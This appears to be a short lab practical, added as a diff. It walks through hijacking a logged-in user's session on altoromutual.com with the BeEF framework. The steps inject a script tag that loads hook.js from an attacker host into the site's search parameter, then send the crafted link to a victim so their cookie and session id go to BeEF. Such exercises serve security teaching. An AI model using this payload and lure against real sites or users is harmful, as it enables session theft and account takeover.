@@ -1,0 +1,17 @@
+Practical 2:
+session sniffing from any website which contains cross scripting vulnerability using  beef (browser exploitation framework) software
+
+step 1 : install firefox browser in host operating OS. Visit mozilla.org website to download and install firefox
+
+step 2: type the following syntax in terminal to install beef
+sudo apt install beef-xss
+
+step 3: click on beef start in menu bar
+step 4: change beef login password to your choice of password and then open http://127.0.0.1:3000/ui/panel in firefox bowser of kali linux
+
+step 5: copy <script src="http://127.0.0.1:3000/hook.js"></script> and paste this script with 
+http://altoromutual.com/search.jsp?query=
+
+step 6: send the link http://altoromutual.com/search.jsp?query=<script src="http://attackerip:3000/hook.js"></script> to target user who already logged in to altoromutual.com.
+
+If that user opens the link while logged in, that will revert cookie and session id to beef
